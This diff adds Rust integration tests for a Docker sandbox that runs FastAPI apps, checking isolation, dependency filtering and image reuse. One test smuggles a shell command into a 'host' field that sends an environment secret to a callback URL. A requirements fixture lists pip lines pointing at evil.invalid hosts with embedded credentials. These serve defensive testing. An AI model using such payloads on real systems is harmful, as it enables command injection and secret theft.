@@ -1,0 +1,364 @@
+//! FastAPI sandboxes. The plans are written by hand, so that these tests are about the
+//! sandbox alone.
+
+use super::*;
+use pc_core::{BuildPlan, ProjectConfig, Stack};
+
+/// Tries TCP connections, a DNS lookup and counts default routes, as `PROBE` does.
+const PROBE: &str = r#"
+import json, socket, sys
+out = {}
+for target in sys.argv[1:]:
+    host, port = target.rsplit(":", 1)
+    try:
+        socket.create_connection((host, int(port)), 3).close()
+        out[target] = "CONNECTED"
+    except OSError as error:
+        out[target] = type(error).__name__
+try:
+    out["dns"] = socket.gethostbyname("example.com")
+except OSError as error:
+    out["dns"] = "failed " + str(error.errno)
+routes = open("/proc/net/route").read().strip().split("\n")[1:]
+out["defaultRoutes"] = sum(1 for line in routes if line.split("\t")[1] == "00000000")
+print(json.dumps(out))
+"#;
+
+fn owned(names: &[&str]) -> Vec<String> {
+    names.iter().map(|n| (*n).to_owned()).collect()
+}
+
+fn plan(files: &[&str], packages: &[&str], stubs: &[&str]) -> BuildPlan {
+    BuildPlan {
+        stack: Stack::Fastapi,
+        entry: "app/main.py".to_owned(),
+        asgi: Some("app.main:app".to_owned()),
+        files: owned(files),
+        excluded: 0,
+        stub_modules: owned(stubs),
+        placeholders: Vec::new(),
+        packages: owned(packages),
+        env: BTreeMap::new(),
+        services: Vec::new(),
+    }
+}
+
+fn fastapi_spec(id: &str, root: &Path, plan: BuildPlan) -> SandboxSpec {
+    SandboxSpec {
+        id: id.to_owned(),
+        instance: id.to_owned(),
+        project: id.to_owned(),
+        root: root.to_owned(),
+        config: pc_analyzer::load_config(root).unwrap_or_else(|_| ProjectConfig::default()),
+        plan,
+    }
+}
+
+fn fixture_plan(stubs: &[&str]) -> BuildPlan {
+    let mut plan = plan(
+        &[
+            "app/__init__.py",
+            "app/main.py",
+            "app/auth.py",
+            "app/db.py",
+            "app/schemas.py",
+            "app/store.py",
+            "app/routers/__init__.py",
+            "app/routers/tools.py",
+            "app/templates/greet.html",
+            "public/hello.txt",
+        ],
+        &["fastapi", "httpx", "jinja2", "pydantic", "uvicorn"],
+        stubs,
+    );
+    plan.env
+        .insert("INTERNAL_API_SECRET".to_owned(), "made-up".to_owned());
+    for router in ["users", "orders", "admin"] {
+        let file = format!("app/routers/{router}.py");
+        if !stubs.contains(&file.as_str()) {
+            plan.files.push(file);
+        }
+    }
+    plan
+}
+
+const OTHER_ROUTERS: [&str; 3] = [
+    "app/routers/users.py",
+    "app/routers/orders.py",
+    "app/routers/admin.py",
+];
+
+async fn start_plan(root: &Path, plan: BuildPlan) -> Result<Run, String> {
+    let id = new_id();
+    let cleanup = Cleanup(id.clone());
+    let sink = Arc::new(MemorySink::default());
+    let guard = guard();
+    let spec = fastapi_spec(&id, root, plan);
+    match Sandbox::start(spec, guard.clone(), sink.clone()).await {
+        Ok(sandbox) => Ok(Run {
+            id,
+            sandbox,
+            sink,
+            guard,
+            _cleanup: cleanup,
+        }),
+        Err(error) => Err(format!("{error:#}\n{}", log(&sink))),
+    }
+}
+
+fn log(sink: &MemorySink) -> String {
+    let events = sink.events();
+    let lines = events.iter().filter(|(kind, _)| *kind == EventKind::Log);
+    let lines: Vec<&str> = lines
+        .filter_map(|(_, data)| data["line"].as_str())
+        .collect();
+    lines.join("\n")
+}
+
+#[tokio::test(flavor = "multi_thread")]
+#[ignore = "needs Docker"]
+async fn a_fastapi_app_is_isolated_and_hardened_like_the_node_one() {
+    let _shared = EVERYONE.read().await;
+    let before = others().await;
+    let run = start_plan(&fixture("vuln-fastapi"), fixture_plan(&[]))
+        .await
+        .unwrap();
+    let app = format!("proofcell-{}-app", run.id);
+    let ids = exec(
+        &app,
+        &[
+            "sh",
+            "-c",
+            "id -un; id -g; ps 2>/dev/null; find /app -name '*.pyc'",
+        ],
+    )
+    .await;
+    assert!(ids.starts_with("app\n1000\n"), "{ids}");
+    assert!(!ids.contains(".pyc"), "{ids}");
+    let expected = Expected {
+        probe: &["python", "-c", PROBE],
+        user: "app",
+        listening: "Uvicorn running on",
+        variables: &[
+            "APP_SECRET",
+            "GPG_KEY",
+            "HOME",
+            "HOSTNAME",
+            "INTERNAL_API_SECRET",
+            "LANG",
+            "PATH",
+            "PORT",
+            "PWD",
+            "PYTHONDONTWRITEBYTECODE",
+            "PYTHONUNBUFFERED",
+            "PYTHON_SHA256",
+            "PYTHON_VERSION",
+            "SHLVL",
+            "OLDPWD",
+            "_",
+        ],
+    };
+    assert_isolated_and_hardened(&run, before, &expected).await;
+}
+
+#[tokio::test(flavor = "multi_thread")]
+#[ignore = "needs Docker"]
+async fn a_fastapi_command_injection_reaches_the_callback_listener() {
+    let _shared = EVERYONE.read().await;
+    let run = start_plan(&fixture("vuln-fastapi"), fixture_plan(&OTHER_ROUTERS))
+        .await
+        .unwrap();
+    let base = run.sandbox.callback_url().unwrap();
+    let body = serde_json::json!({
+        "host": format!(
+            "x; python -c \"import os, urllib.request as u; \
+             u.urlopen('{base}/hit?c=' + os.environ['INTERNAL_API_SECRET'])\""
+        ),
+    })
+    .to_string();
+    let json = [("content-type", "application/json")];
+    let response = run
+        .sandbox
+        .send(&request("POST", "/tools/ping", &json, Some(&body)))
+        .await
+        .unwrap();
+    assert_eq!(response.status, 200, "{}", response.body);
+    let callbacks = run.sandbox.drain_callbacks().await;
+    assert_eq!(callbacks.len(), 1, "{callbacks:?}");
+    let canary = run.sandbox.canaries()[0].value.clone();
+    assert_eq!(callbacks[0].path, format!("/hit?c={canary}"));
+    // The other routers were replaced by empty ones.
+    assert_eq!(get(&run.sandbox, "/users/search?q=a").await.status, 404);
+    destroy(&run.id).await.unwrap();
+    assert_eq!(labelled(&run.id).await, Vec::<String>::new());
+}
+
+/// Lines that would make pip fetch or run something of the project's choosing, and one
+/// package that only comes as source.
+const REQUIREMENTS: &str = "--index-url https://index.evil.invalid/simple
+--extra-index-url https://me:hunter2@extra.evil.invalid/simple
+--find-links https://links.evil.invalid/
+--trusted-host evil.invalid
+git+https://me:hunter2@git.evil.invalid/x.git#egg=gitpkg
+urlpkg @ https://url.evil.invalid/urlpkg.tar.gz
+-e .
+-r other.txt
+-evil==1
+fastapi==0.168.5 --install-option=--evil
+docopt==0.6.2
+";
+
+const MAIN: &str = "import os
+from fastapi import FastAPI
+from app.other import router
+
+app = FastAPI()
+app.include_router(router)
+
+
+@app.get('/die')
+def die():
+    os._exit(3)
+
+
+@app.get('/ok')
+def ok():
+    return 'ok'
+";
+
+fn hostile_project(main: &str) -> tempfile::TempDir {
+    project(&[
+        ("requirements.txt", REQUIREMENTS),
+        ("setup.py", "raise SystemExit('the project was installed')"),
+        ("app/__init__.py", ""),
+        ("app/main.py", main),
+        (
+            "app/other.py",
+            "raise RuntimeError('this module is left out')",
+        ),
+    ])
+}
+
+fn hostile_plan() -> BuildPlan {
+    plan(
+        &["app/__init__.py", "app/main.py"],
+        &["fastapi", "docopt", "gitpkg", "urlpkg", "-evil", "--pre"],
+        &["app/other.py"],
+    )
+}
+
+#[tokio::test(flavor = "multi_thread")]
+#[ignore = "needs Docker"]
+async fn only_checked_names_reach_pip_and_a_package_needing_a_build_is_named() {
+    let _shared = EVERYONE.read().await;
+    let dir = hostile_project(MAIN);
+    let run = start_plan(dir.path(), hostile_plan()).await.unwrap();
+    let app = format!("proofcell-{}-app", run.id);
+    let given = exec(
+        &app,
+        &[
+            "sh",
+            "-c",
+            "cd /pc-deps; ls; cat requirements.txt constraints.txt",
+        ],
+    )
+    .await;
+    assert_eq!(
+        given,
+        "constraints.txt\nrequirements.txt\nfastapi\nuvicorn\nfastapi==0.168.5\n"
+    );
+    let log = log(&run.sink);
+    for said in [
+        "docopt is not installed: pypi.org has no wheel of it",
+        "added uvicorn",
+        "refused gitpkg",
+        "refused urlpkg",
+        "is not the name of a package",
+        "an editable install is not done",
+    ] {
+        assert!(log.contains(said), "no `{said}`\n{log}");
+    }
+    for unwanted in ["evil.invalid", "hunter2"] {
+        assert!(!log.contains(unwanted), "{log}");
+    }
+
+    // A request that ends the process: the app is brought back for the next one.
+    assert!(
+        run.sandbox
+            .send(&request("GET", "/die", &[], None))
+            .await
+            .is_err()
+    );
+    assert_eq!(get(&run.sandbox, "/ok").await.status, 200);
+    destroy(&run.id).await.unwrap();
+    assert_eq!(labelled(&run.id).await, Vec::<String>::new());
+
+    let needs_it = hostile_project(&format!("import docopt\n{MAIN}"));
+    let message = start_plan(needs_it.path(), hostile_plan())
+        .await
+        .err()
+        .expect("it cannot start");
+    for said in [
+        "No module named 'docopt'",
+        "Not installed in the sandbox: docopt, gitpkg, urlpkg.",
+    ] {
+        assert!(message.contains(said), "{message}");
+    }
+}
+
+#[tokio::test(flavor = "multi_thread")]
+#[ignore = "needs Docker"]
+async fn a_fastapi_app_is_built_once_and_its_missing_files_are_named() {
+    let _shared = EVERYONE.read().await;
+    let main = "from pathlib import Path
+from fastapi import FastAPI
+
+page = (Path(__file__).parent.parent / 'dist' / 'index.html').read_text()
+app = FastAPI()
+
+
+@app.get('/size')
+def size():
+    return len(page)
+";
+    let dir = project(&[
+        ("requirements.txt", "fastapi==0.168.5\nuvicorn==0.58.0\n"),
+        ("app/__init__.py", ""),
+        ("app/main.py", main),
+    ]);
+    let wanted = || plan(&["app/__init__.py", "app/main.py"], &["fastapi"], &[]);
+    let message = start_plan(dir.path(), wanted())
+        .await
+        .err()
+        .expect("it cannot start");
+    for said in ["not in the sandbox: dist/index.html.", "\"placeholders\""] {
+        assert!(message.contains(said), "{message}");
+    }
+    let mut built = wanted();
+    built.placeholders = owned(&["dist/index.html"]);
+    let run = start_plan(dir.path(), built.clone()).await.unwrap();
+    assert_eq!(get(&run.sandbox, "/size").await.body, "0");
+    let first = log(&run.sink);
+    // The packages of the failed start are used again.
+    assert!(first.contains("not installing again"), "{first}");
+    assert!(!first.contains("pip install"), "{first}");
+    drop(run);
+
+    let owner = new_id();
+    for again in [false, true] {
+        let id = new_id();
+        let _cleanup = Cleanup(id.clone());
+        let sink = Arc::new(MemorySink::default());
+        let mut spec = fastapi_spec(&id, dir.path(), built.clone());
+        spec.instance = owner.clone();
+        spec.project = owner.clone();
+        let _sandbox = Sandbox::start(spec, guard(), sink.clone()).await.unwrap();
+        let lines = log(&sink);
+        assert!(!lines.contains("pip install"), "{lines}");
+        if again {
+            assert!(lines.contains("reusing the image"), "{lines}");
+        }
+        assert!(!dir.path().join("dist").exists(), "the project was changed");
+    }
+    remove_images(&owner, &owner).await.unwrap();
+}
